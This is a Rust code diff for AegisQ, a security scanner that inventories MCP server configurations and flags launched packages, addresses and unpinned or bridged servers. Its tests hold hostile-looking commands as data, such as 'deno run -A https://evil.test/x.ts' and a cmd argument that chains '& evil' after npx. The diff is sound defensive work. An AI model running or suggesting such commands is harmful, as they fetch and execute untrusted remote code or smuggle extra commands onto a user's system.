@@ -5,20 +5,27 @@
 //! (`KNOWN_FILES`), or when it is a JSON file (`.json`, `.jsonc`,
 //! `.code-workspace`) that names servers. Servers are the members of an
 //! object under one of `CERTAIN_KEYS` at any depth (`devcontainer.json`,
-//! a workspace file), under a `servers` or `mcp` key when they have a
-//! `command` or an address (by shape), and of a known file as a whole when
-//! it has no such key. JSON with comments, trailing commas (VS Code's
-//! `mcp.json`) or a byte order mark is accepted, and a key given twice is
-//! read twice.
+//! a workspace file; `McpServers`, `mcp-servers` and the like are the same
+//! key), under a `servers` or `mcp` key when they have a `command` or an
+//! address (by shape; below the top level `servers` counts only with a
+//! `command`, since many programs have addresses there), and of a known file
+//! as a whole when it has no such key. JSON with comments, trailing commas (VS
+//! Code's `mcp.json`) or a byte order mark is accepted, and a key given twice
+//! is read twice.
 //!
 //! **What names servers and is not read is counted.** A member with a command
 //! or an address is a server, whatever its name (`projects`, `version`).
 //! Servers given as a list, a string or an entry without a command or an
-//! address, a known file that names none, and YAML and TOML with such a key
-//! each give a warning, and the file is a coverage failure. One limit is kept
-//! on purpose: in
-//! Claude Code's own `.claude.json`, only the top-level and per-project
-//! `mcpServers` are looked at, since the rest is the user's history.
+//! address, a known file that names none, the `mcp_config` of a desktop
+//! extension, YAML and TOML with such a key (or with `mcp` or `servers` and a
+//! `command` below it), the front matter of a Markdown file, and
+//! `mcpServers: {` with a command or an address in JavaScript, TypeScript and
+//! Python each give a warning, and the file is a coverage failure. Limits kept
+//! on purpose: in Claude Code's own `.claude.json`, only the top-level and
+//! per-project `mcpServers` are looked at, since the rest is the user's
+//! history; the text of a Markdown file and other source languages are not
+//! looked at; and servers under a key that has none of these names are not
+//! seen.
 //!
 //! **Bounded.** Files over [`MAX_FILE`] bytes or nested deeper than
 //! [`MAX_DEPTH`] are skipped with a warning; at most [`MAX_SERVERS`]
@@ -36,23 +43,29 @@
 //! |---|---|---|
 //! | server name (the key) | control and other invisible characters dropped, secrets masked, at most 64 characters | a name that holds a URL |
 //! | `command` | the base name (`npx`, a path's last segment; the first word of a list, where the client takes one) when it is a plain program name (`[A-Za-z0-9._+-]`, at most 64) | the rest of the path; a command with embedded arguments or spaces entirely |
-//! | `args` | for the launchers named below only: each package or image, when it is a plain name of a registry, every flag before it is known to the launcher's flag table, and it matches no credential pattern; and whether it is pinned to one exact version | every other argument; a path, URL, repository or alias in a package's place; the package after an unknown flag |
+//! | `args` | for the launchers named below only: each package or image, when it is a plain name of a registry, every flag before it is known to the launcher's flag table, and it matches no credential pattern; and whether it is pinned to one exact version. For every command, the scheme, host and port of an argument that is an `http` or `https` address | every other argument; a path, URL, repository or alias in a package's place; the package after an unknown flag |
 //! | `env` | variable names, when well formed and unlike a credential | every value |
 //! | `url`, `serverUrl`, `httpUrl` | each normalised: scheme, host, port ([`super::endpoint::normalise`]) | userinfo, path, query, fragment |
 //! | `headers` | header names, when well formed and unlike a credential | every value |
 //!
 //! **Launchers.** Read are `npx`, `npm exec`, `pnpm dlx`, `pnpx`, `yarn dlx`,
 //! `bunx`, `bun x`, `uvx`, `uv tool run`, `pipx run`, `docker run`, `docker
-//! container run` (also of `podman`), and each of them after `cmd /c`. Other
+//! container run` (also of `podman`), and each of them after `cmd /c`. A
+//! package that is itself an interpreter or a launcher (`npx tsx x.ts`, `uvx
+//! python`) is not the program that runs: it keeps its name, unpinned. Other
 //! forms that can run a package (`uv run`, `npm run`, `docker exec` and
 //! `compose`, `deno run npm:…`, `python -m pipx`, `go run`, `nix run` and the
 //! like) and shells give a server without a package and a note that says so.
-//! A program that is none of these is listed by its name, without a note: a
-//! script or an own launcher may still start another program.
+//! So do programs that start another one (`mise exec -- npx …`, `dotenvx run`,
+//! `nerdctl run`), when they are known or a launcher's name stands among their
+//! arguments. A program that is none of these is listed by its name, without a
+//! note: a script or an own launcher may still start another program.
 //!
 //! An asset has one package and one address. A server that installs more
 //! packages (`npx -p a -p b`, `uvx --with b a`) or names more addresses gives
-//! one asset for each, so that a policy sees them all. A package whose
+//! one asset for each, so that a policy sees them all. An address among the
+//! arguments counts too: `npx mcp-remote@1.2.3 https://…` is a server on that
+//! host, and the pin is one of the bridge only. A package whose
 //! registry is not certain (the launcher is given by its path, another
 //! package index is set, `env` sets `PATH` or code to load), or that another
 //! interpreter or container engine runs (`--python` with anything but a
@@ -148,6 +161,10 @@ pub const NOTE_FORM: &str =
 pub const NOTE_NOT_UNDERSTOOD: &str = "the entry has no command or address that AegisQ reads, so what it starts is not known";
 pub const NOTE_MORE_PACKAGES: &str = "the command installs more than one package; each is listed";
 pub const NOTE_MORE_URLS: &str = "the server has more than one url; each is listed";
+pub const NOTE_ARGUMENT_URL: &str = "an address is given in the arguments, so the program may connect to it";
+pub const NOTE_BRIDGE: &str =
+    "the package only connects to another server or starts one: its version pin says nothing about the server that answers";
+pub const NOTE_RUNNER: &str = "the package is an interpreter or a launcher, so it does not say what runs";
 pub const NOTE_NAME_DROPPED: &str = "the server's name holds a URL or a credential, or is too long, and is not recorded in full";
 pub const NOTE_ENTRY_DROPPED: &str = "an env or headers name is not a plain name, or looks like a credential, and is not recorded";
 /// Every note of a server.
@@ -182,6 +199,9 @@ pub const NOTES: &[&str] = &[
     NOTE_NOT_UNDERSTOOD,
     NOTE_MORE_PACKAGES,
     NOTE_MORE_URLS,
+    NOTE_ARGUMENT_URL,
+    NOTE_BRIDGE,
+    NOTE_RUNNER,
     NOTE_NAME_DROPPED,
     NOTE_ENTRY_DROPPED,
 ];
@@ -189,8 +209,19 @@ pub const NOTES: &[&str] = &[
 pub const NAME_DROPPED: &str = "(name not recorded)";
 
 /// File names (lower case) of known MCP client configurations.
-pub const KNOWN_FILES: &[&str] =
-    &[".mcp.json", "mcp.json", "claude_desktop_config.json", "mcp_config.json", "mcp_settings.json", "cline_mcp_settings.json"];
+pub const KNOWN_FILES: &[&str] = &[
+    ".mcp.json",
+    "mcp.json",
+    "claude_desktop_config.json",
+    "mcp_config.json",
+    "mcp_settings.json",
+    "cline_mcp_settings.json",
+    "mcp_servers.json",
+    "mcp-servers.json",
+    "mcpservers.json",
+];
+/// Endings of a copy of such a file that is there to be filled in.
+const TEMPLATE_ENDINGS: &[&str] = &[".example", ".sample", ".template", ".tmpl", ".dist"];
 /// The directories (lower case) whose `settings.json` is a client's own
 /// (Gemini CLI, VS Code in a workspace and per user).
 const SETTINGS_DIRS: &[&str] = &[".gemini", ".vscode", "user"];
@@ -215,37 +246,68 @@ enum Kind {
 /// Keys that name MCP servers wherever they are: most clients', Python and
 /// Codex spellings, Zed's, and VS Code's in one dotted key.
 const CERTAIN_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers"];
+/// A desktop extension's own server (`manifest.json`).
+const EXTENSION_KEY: &str = "mcp_config";
 /// The keys whose place the index of a file keeps.
-const SITE_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp", "projects", "properties"];
+const SITE_KEYS: &[&str] =
+    &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp", "projects", "properties", EXTENSION_KEY];
 /// The keys of [`SITE_KEYS`] that have servers below them.
 const GROUP_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp"];
 /// Members beside servers that name none, unless they start something.
 const OTHER_MEMBERS: &[&str] = &["$schema", "inputs", "version", "name", "description", "projects", "properties"];
 
+/// The key of [`SITE_KEYS`] that `key` is: itself, or `mcpServers` in another
+/// spelling (`McpServers`, `mcp-servers`), or VS Code's older dotted key.
+fn site_key(key: &str) -> Option<&'static str> {
+    if let Some(k) = SITE_KEYS.iter().find(|k| **k == key) {
+        return Some(k);
+    }
+    if key == "chat.mcp.servers" {
+        return Some("mcp.servers");
+    }
+    let mut letters = key.bytes().filter(|b| !matches!(b, b'-' | b'_')).map(|b| b.to_ascii_lowercase());
+    (key.len() <= 12 && "mcpservers".bytes().all(|b| letters.next() == Some(b)) && letters.next().is_none()).then_some("mcpServers")
+}
+
 /// A JSON string that may spell one of the server keys, with or without
 /// `\u` escapes.
-static SERVER_KEY_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""(?:[A-Za-z_.]|\\u00[0-9A-Fa-f]{2}){3,15}""#).expect("key regex"));
+static SERVER_KEY_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""(?:[A-Za-z_.-]|\\u00[0-9A-Fa-f]{2}){3,16}""#).expect("key regex"));
+/// A key that is certain, in one of the spellings of [`site_key`].
+static CERTAIN_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#""(?:(?i:mcp[_-]?servers)|context_servers|(?:chat\.)?mcp\.servers|mcp_config)""#).expect("certain regex")
+});
+/// `mcpServers` in one of its spellings but `mcp_servers`.
+static MCP_SERVERS_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#"mcpServers|"(?i:mcp-?servers)""#).expect("mcpServers regex"));
 /// A `servers` or `mcp` key whose value is an object (an OpenAPI document's
 /// `servers` is a list).
 static SERVERS_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""(?:servers|mcp)"\s*:\s*\{"#).expect("object regex"));
-static MCP_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""mcp"\s*:\s*\{"#).expect("object regex"));
+static MCP_OBJECT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#""mcp"\s*:\s*[\{\[]"#).expect("object regex"));
 /// The name as a key: `mcpServers:` in YAML, also in flow style, and the
 /// part of a TOML table (`[mcp_servers.x]`, `[profiles.dev.mcp_servers.x]`).
 /// A longer word is another key (`approved_mcp_servers` of a policy).
 static OTHER_FORMAT_RE: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r#"(?:^|[^A-Za-z0-9_])(?:mcpServers|mcp_servers)["']?[ \t]*(?:[:=.\]]|\r?$)"#).expect("other format regex")
+    Regex::new(r#"(?:^|[^A-Za-z0-9_-])(?:mcpServers|mcp_servers|mcp-servers|McpServers|MCPServers)["']?[ \t]*(?:[:=.\]]|\r?$)"#)
+        .expect("other format regex")
 });
+/// `mcpServers: {`, `mcp_servers={` and `x["mcpServers"] = {` in source code,
+/// and what makes the object one of servers.
+static SOURCE_RE: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"\b(?:mcpServers|mcp_servers)["']?\]?\s*[:=]\s*[\{\[]"#).expect("source regex"));
+static SOURCE_SERVER_RE: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"\b(?:command|url|serverUrl|httpUrl)["']?\s*[:=]\s*["'`\[]"#).expect("source server regex"));
 
 /// Whether `text` names one of [`CERTAIN_KEYS`], and whether it names a
 /// `servers` or an `mcp` object, as a client would read them: an escaped
 /// spelling (`"mcp\u0053ervers"`) is the same key.
 fn server_keys(text: &str) -> (bool, bool) {
-    let mut certain = CERTAIN_KEYS.iter().any(|k| text.contains(&format!("\"{k}\"")));
-    let mut plain = text.contains("\"servers\"") || MCP_OBJECT_RE.is_match(text);
+    let mut certain = CERTAIN_RE.is_match(text);
+    // A comment may stand between the key and its value (U5A-2).
+    let mcp = || text.contains("\"mcp\"") && (MCP_OBJECT_RE.is_match(text) || MCP_OBJECT_RE.is_match(&strip_jsonc(text).0));
+    let mut plain = text.contains("\"servers\"") || mcp();
     if !(certain && plain) && text.contains("\\u00") {
         for m in SERVER_KEY_RE.find_iter(text).filter(|m| m.as_str().contains('\\')) {
             match serde_json::from_str::<String>(m.as_str()).as_deref() {
-                Ok(k) if CERTAIN_KEYS.contains(&k) => certain = true,
+                Ok(k) if site_key(k).is_some_and(|k| CERTAIN_KEYS.contains(&k) || k == EXTENSION_KEY) => certain = true,
                 Ok("servers" | "mcp") => plain = true,
                 _ => {}
             }
@@ -261,15 +323,27 @@ fn is_settings(file_name: &str, rel_path: &str) -> bool {
     file_name.eq_ignore_ascii_case("settings.json") && SETTINGS_DIRS.contains(&parent.as_str())
 }
 
+/// The name of [`KNOWN_FILES`] that a file goes by: its own, the one that it
+/// is a template of (`.mcp.json.example`), or the one it is in another
+/// dialect of JSON (`mcp.json5`).
+fn known_file(file_name: &str) -> Option<&'static str> {
+    let lower = file_name.to_ascii_lowercase();
+    let mut n = TEMPLATE_ENDINGS.iter().find_map(|e| lower.strip_suffix(e)).unwrap_or(&lower);
+    if n.ends_with(".json5") || n.ends_with(".jsonc") {
+        n = &n[..n.len() - 1];
+    }
+    KNOWN_FILES.iter().find(|k| **k == n).copied()
+}
+
 /// Whether the name of a file, not what it holds, makes it a client's own.
 pub(crate) fn goes_by_name(file_name: &str, rel_path: &str) -> bool {
     let n = file_name.to_ascii_lowercase();
-    KNOWN_FILES.contains(&n.as_str()) || n == CLAUDE_CODE_FILE || is_settings(file_name, rel_path)
+    known_file(file_name).is_some() || n == CLAUDE_CODE_FILE || is_settings(file_name, rel_path)
 }
 
 fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
     let n = file_name.to_ascii_lowercase();
-    if KNOWN_FILES.contains(&n.as_str()) {
+    if known_file(file_name).is_some() {
         return Some(Kind::Known);
     }
     if ![".json", ".jsonc", ".code-workspace"].iter().any(|e| n.ends_with(e)) {
@@ -292,9 +366,88 @@ fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
 /// from the file: its `env` holds secrets too.
 pub(crate) fn named_in_other_format(text: &str) -> (bool, bool) {
     let escaped = text.contains("\\u00") && server_keys(text).0;
-    let named = escaped || text.contains("mcpServers") || text.contains("mcp_servers");
+    let known = ["mcpServers", "mcp_servers", "mcp-servers", "McpServers", "MCPServers"].iter().any(|k| text.contains(k));
     let as_key = || text.lines().any(|line| OTHER_FORMAT_RE.find(line).is_some_and(|m| m.start() < comment_start(line)));
-    (named, named && (escaped || as_key()))
+    let certain = escaped || (known && as_key()) || starts_in_block(text);
+    (known || certain, certain)
+}
+
+/// Whether a YAML block or a TOML table called `mcp` or `servers` starts a
+/// program: a `command` anywhere below it, and below `mcp` an address too.
+fn starts_in_block(text: &str) -> bool {
+    if !text.contains("command") && !text.contains("mcp") {
+        return false;
+    }
+    let bare = |s: &str| -> String { s.trim().trim_matches(['"', '\'']).to_string() };
+    let starts = |key: &str, mcp: bool| key == "command" || (mcp && matches!(key, "url" | "serverUrl" | "httpUrl"));
+    // The table that is open, and the block with its indentation: whether it
+    // is called `mcp`.
+    let mut table: Option<bool> = None;
+    let mut block: Option<(usize, bool)> = None;
+    for line in text.lines() {
+        let line = &line[..comment_start(line)];
+        let body = line.trim_start();
+        let indent = line.len() - body.len();
+        let body = body.trim_end();
+        if body.is_empty() {
+            continue;
+        }
+        if let Some(header) = body.strip_prefix('[').and_then(|b| b.strip_suffix(']')) {
+            let has = |name: &str| header.trim_matches(['[', ']']).split('.').any(|part| bare(part) == name);
+            table = if has("mcp") { Some(true) } else { has("servers").then_some(false) };
+            continue;
+        }
+        let item = body.trim_start_matches(['-', ' ']);
+        let Some(at) = item.find([':', '=']) else { continue };
+        let (key, value) = (bare(&item[..at]), item[at + 1..].trim());
+        // `mcp.servers.a.command = "npx"`
+        let mut path = key.rsplit('.').map(bare);
+        let last = path.next().unwrap_or_default();
+        if path.any(|p| p == "mcp") && starts(&last, true) || table.is_some_and(|mcp| starts(&last, mcp)) {
+            return true;
+        }
+        if let Some((outer, mcp)) = block {
+            if indent > outer || (indent == outer && body.starts_with('-')) {
+                if starts(&key, mcp) {
+                    return true;
+                }
+                block = Some((outer, mcp || key == "mcp"));
+            } else {
+                block = None;
+            }
+        }
+        if block.is_none() && matches!(key.as_str(), "mcp" | "servers") {
+            if value.is_empty() {
+                block = Some((indent, key == "mcp"));
+            } else if value.starts_with(['{', '[']) && value.contains("command") {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+/// Whether the front matter of a Markdown file names MCP servers, as the
+/// description of an agent or a skill does.
+pub(crate) fn named_in_front_matter(text: &str) -> bool {
+    let text = text.strip_prefix('\u{feff}').unwrap_or(text);
+    let Some(rest) = text.strip_prefix("---").filter(|r| r.trim_start_matches([' ', '\t', '\r']).starts_with('\n')) else { return false };
+    let end = rest.find("\n---").unwrap_or(rest.len());
+    named_in_other_format(&rest[..end]).1
+}
+
+/// Whether source code writes MCP servers out: an object under one of the
+/// usual names that has a command or an address close by.
+pub(crate) fn named_in_source(text: &str) -> bool {
+    /// How far the first server's command is looked for.
+    const NEAR: usize = 600;
+    SOURCE_RE.find_iter(text).any(|m| {
+        let mut end = (m.end() + NEAR).min(text.len());
+        while !text.is_char_boundary(end) {
+            end -= 1;
+        }
+        SOURCE_SERVER_RE.is_match(&text[m.end()..end])
+    })
 }
 
 /// Where the comment of a YAML or TOML line starts, or its length: at a `#`
@@ -864,6 +1017,9 @@ enum Claim {
     Certain,
     /// It may name something else: the members' shape decides.
     Shape,
+    /// The same below the top level, where much else is called `servers`: only
+    /// a command counts there, and under `mcp` an address.
+    Deep,
     /// The whole of a file with a known name: servers without a key.
     Flat,
 }
@@ -880,8 +1036,8 @@ struct Group {
 
 /// The groups of a file. For Claude Code's `~/.claude.json` they are the
 /// top-level `mcpServers`, then each project's. Else every key of
-/// [`CERTAIN_KEYS`], `servers` at the top level or inside `mcp`, and `mcp`
-/// itself at the top level (opencode); with `flat`, also the top level.
+/// [`CERTAIN_KEYS`], `servers` and `mcp` (opencode); with `flat`, also the top
+/// level.
 /// A key inside a group is a server's own text, and no group.
 fn groups(index: &Index, kind: Kind, claude_code: bool, flat: bool) -> Vec<Group> {
     let mut out: Vec<(usize, Group)> = Vec::new();
@@ -896,7 +1052,8 @@ fn groups(index: &Index, kind: Kind, claude_code: bool, flat: bool) -> Vec<Group
             // Schema), not a list of servers.
             Some(if s.parent == "properties" { Claim::Shape } else { Claim::Certain })
         } else {
-            (s.depth == 1 && matches!(s.key, "servers" | "mcp")).then_some(Claim::Shape)
+            let place = matches!(s.key, "servers" | "mcp") && (s.depth == 1 || s.parent != "properties");
+            place.then_some(if s.depth == 1 { Claim::Shape } else { Claim::Deep })
         };
         let Some(claim) = claim.filter(|_| s.at >= inside) else { continue };
         if claim == Claim::Certain {
@@ -964,7 +1121,7 @@ impl<'a> Index<'a> {
                             false => Cow::Borrowed(key),
                         };
                         last = ("", None);
-                        if let Some(site) = SITE_KEYS.iter().find(|k| **k == key) {
+                        if let Some(site) = site_key(&key) {
                             last = (site, Some(sites.len()));
                             let value = clean.len() - after.len() + 1;
                             let parent = open.last().map_or("", |o| o.0);
@@ -1058,7 +1215,7 @@ fn base_name(command: &str) -> Option<String> {
 
 fn program(base: &str) -> &str {
     let lower = base.len();
-    for ext in [".exe", ".cmd", ".bat"] {
+    for ext in [".exe", ".cmd", ".bat", ".ps1"] {
         if base.to_ascii_lowercase().ends_with(ext) {
             return &base[..lower - ext.len()];
         }
@@ -1858,12 +2015,56 @@ pub fn launch(command: &str, args: &[String]) -> Launch {
         ("cmd", _) => cmd(args),
         _ => return other_launch(&name, args),
     };
+    let l = runner(l);
     // A shell or an unread form names no package that could be another's.
     if base == command || l == unread_form() || l == own_command() {
         l
     } else {
         l.doubted(NOTE_LAUNCHER_PATH)
     }
+}
+
+/// `l`, when its package runs whatever its arguments say (`npx tsx x.ts`), or
+/// is none (`uvx python` starts an interpreter and installs nothing of that
+/// name, <https://docs.astral.sh/uv/guides/tools/>): a pin of it pins nothing.
+fn runner(l: Launch) -> Launch {
+    let registry = matches!(l.ecosystem, Some("npm" | "pypi"));
+    if registry && l.command.is_none() && l.package.as_deref().is_some_and(runs_anything) {
+        return l.doubted(NOTE_RUNNER);
+    }
+    l
+}
+
+/// Packages that connect a client to a server elsewhere, or fetch and start
+/// one: what answers is named by their arguments.
+const BRIDGES: &[&str] = &["mcp-remote", "@smithery/cli", "mcp-proxy", "supergateway"];
+
+/// The addresses among a program's arguments: an argument of its own, or the
+/// value of a flag. Not the ones that say where a package is taken from, which
+/// have a note of their own, and not the value of a variable (`docker run -e
+/// X=https://…`). The flag says whether all of them could be read.
+fn argument_addresses(args: &[String]) -> (Vec<AiEndpoint>, bool) {
+    const INDEXES: &[&str] =
+        &["--registry", "--index-url", "-i", "--index", "--default-index", "--extra-index-url", "--find-links", "-f", "--from", "--with"];
+    let (mut out, mut all) = (Vec::new(), true);
+    let mut before = "";
+    for a in args {
+        let (flag, value) = match a.split_once('=') {
+            Some((flag, value)) if flag.starts_with('-') => (flag, value),
+            _ => (before, a.as_str()),
+        };
+        before = a;
+        let web = ["http://", "https://"].iter().any(|p| value.get(..p.len()).is_some_and(|v| v.eq_ignore_ascii_case(p)));
+        if !web || INDEXES.contains(&flag) {
+            continue;
+        }
+        match endpoint::normalise(value) {
+            Some(e) if !out.contains(&e) => out.push(e),
+            Some(_) => {}
+            None => all = false,
+        }
+    }
+    (out, all)
 }
 
 /// The launch of a program that is no launcher, or a launcher's in a form
@@ -1878,6 +2079,11 @@ fn other_launch(name: &str, args: &[String]) -> Launch {
         "go" => has(&["run"]),
         "dotnet" => has(&["tool", "dnx"]),
         _ if matches!(family(name), "python" | "py") => has(&["pip", "pipx", "uv", "uvx"]),
+        // Programs that set something up and start the command after it, and
+        // container tools beside those that are read.
+        "mise" | "asdf" | "direnv" | "devbox" | "volta" | "fnm" | "nvm" | "proto" | "dotenvx" | "dotenv" | "op" | "doppler"
+        | "infisical" | "poetry" | "pdm" | "hatch" | "rye" | "conda" | "mamba" | "micromamba" | "nerdctl" | "docker-compose"
+        | "podman-compose" => has(&["run", "exec", "x", "up", "compose", "container", "--"]),
         _ => false,
     };
     if form {
@@ -1910,10 +2116,15 @@ fn other_launch(name: &str, args: &[String]) -> Launch {
         "wsl",
     ];
     if SHELLS.contains(&name) {
-        own_command()
-    } else {
-        Launch::default()
+        return own_command();
     }
+    // Any other program with a launcher's name after it (`cross-env A=1 npx p`).
+    const LAUNCHERS: &[&str] = &["npx", "bunx", "pnpx", "uvx", "pipx", "npm", "pnpm", "yarn", "docker", "podman"];
+    let launches = |a: &String| base_name(a).is_some_and(|b| LAUNCHERS.contains(&program(&b).to_ascii_lowercase().as_str()));
+    if args.iter().any(launches) {
+        return unread_form();
+    }
+    Launch::default()
 }
 
 /// Whether an environment variable makes a package manager take packages from
@@ -2104,7 +2315,7 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
     let mut out = Vec::new();
     // Servers listed, and servers or lists of them that are not read.
     let (mut count, mut unread, mut truncated) = (0usize, 0usize, false);
-    let known_name = is_object && !claude_code && KNOWN_FILES.contains(&name.as_str());
+    let known_name = is_object && !claude_code && known_file(&name).is_some();
     let groups = groups(&index, kind, claude_code, known_name);
     let keyed = groups.iter().any(|g| g.claim == Claim::Certain);
     let mut found_in: Vec<(usize, usize)> = Vec::new();
@@ -2114,6 +2325,10 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
             unread += 1;
             continue;
         };
+        let starts = |s: &Server| s.command.present() || (g.key == "mcp" && s.starts());
+        if g.claim == Claim::Deep && !servers.commands && !servers.items.iter().any(|(_, s)| starts(s)) {
+            continue;
+        }
         truncated |= servers.truncated;
         let certain = g.claim == Claim::Certain;
         // The keys of other groups, and members that are no servers. The name
@@ -2136,7 +2351,7 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
             unread += 1;
         }
         // A file that only clients read, with a content and no server.
-        if flat && members && !shaped && !keyed && !MIXED_FILES.contains(&name.as_str()) {
+        if flat && members && !shaped && !keyed && !known_file(&name).is_some_and(|n| MIXED_FILES.contains(&n)) {
             unread += 1;
         }
         if certain || shaped {
@@ -2169,6 +2384,9 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
             out.extend(server_assets(&place, name.as_deref(), &s, listed, user));
         }
     }
+    // The one server of a desktop extension is counted and not listed.
+    let extension = |s: &&Site| s.key == EXTENSION_KEY && clean.get(s.value..).is_some_and(|v| v.trim_start().starts_with('{'));
+    unread += if claude_code { 0 } else { index.sites.iter().filter(extension).count() };
     if truncated {
         warnings.push(format!("more than {MAX_SERVERS} MCP servers; the rest are not reported"));
     }
@@ -2180,7 +2398,7 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
     }
     // Zed's, VS Code's or opencode's settings hold more than servers, and
     // only the servers' values may be secrets.
-    let mixed = kind != Kind::Known && !clean.contains("mcpServers") && !clean.contains("\\u00");
+    let mixed = kind != Kind::Known && !MCP_SERVERS_RE.is_match(&clean) && !clean.contains("\\u00");
     let rest = mixed.then(|| blank(text, &found_in));
     Found { assets: out, bare_values: false, rest, broken: false }
 }
@@ -2326,7 +2544,36 @@ fn server_assets(place: &Place, name: Option<&str>, s: &Server, known: bool, use
                 notes.push(NOTE_MORE_PACKAGES);
             }
         }
+        let bridge = l.package.as_deref().is_some_and(|p| BRIDGES.contains(&p));
         notes.extend(set_launch(&mut a, l));
+        if bridge {
+            notes.push(NOTE_BRIDGE);
+        }
+        // An address in the arguments stands beside the command as `url` does,
+        // so a policy asks for its approval too (U5A-3).
+        let (addresses, all) = argument_addresses(&s.args.items);
+        if !all && !notes.contains(&NOTE_URL_DROPPED) {
+            notes.push(NOTE_URL_DROPPED);
+        }
+        if !addresses.is_empty() {
+            notes.push(NOTE_ARGUMENT_URL);
+        }
+        for e in addresses {
+            if a.endpoint.is_none() {
+                notes.extend((plain_http(&e) && !notes.contains(&NOTE_PLAIN_HTTP)).then_some(NOTE_PLAIN_HTTP));
+                a.endpoint = Some(e);
+            } else if a.endpoint.as_ref() != Some(&e) && !more.iter().any(|m| m.endpoint.as_ref() == Some(&e)) {
+                let mut x = a.clone();
+                let mut n = vec![NOTE_ARGUMENT_URL];
+                n.extend(plain_http(&e).then_some(NOTE_PLAIN_HTTP));
+                x.endpoint = Some(e);
+                x.notes = n.into_iter().map(str::to_string).collect();
+                more.push(x);
+                if !notes.contains(&NOTE_MORE_URLS) {
+                    notes.push(NOTE_MORE_URLS);
+                }
+            }
+        }
     }
     if s.env_file.present() && !notes.contains(&NOTE_ENV_FILE) {
         notes.push(NOTE_ENV_FILE);
@@ -3565,7 +3812,6 @@ mod tests {
             ("docker", &["exec", "-i", "x", "evil"]),
             ("docker", &["mcp", "gateway", "run"]),
             ("deno", &["run", "-A", "npm:evil"]),
-            ("deno", &["run", "-A", "https://evil.test/x.ts"]),
             ("python3", &["-m", "pipx", "run", "evil"]),
             ("python3.12", &["-m", "uv", "tool", "run", "evil"]),
             ("go", &["run", "evil.test/x@latest"]),
@@ -3575,6 +3821,9 @@ mod tests {
         ] {
             assert_eq!(shown(command, call, ""), (None, None, vec![NOTE_FORM.to_string()]), "{command} {call:?}");
         }
+        // The address of a script is an address in the arguments (U5A-3).
+        let script = shown("deno", &["run", "-A", "https://evil.test/x.ts"], "");
+        assert_eq!(script, (None, None, vec![NOTE_FORM.to_string(), NOTE_ARGUMENT_URL.to_string()]));
         for (command, call) in [
             ("cmd", &["/c", "npx -y evil"][..]),
             ("cmd", &["/c", "npx", "-y", "good@1.0.0", "&", "evil"]),
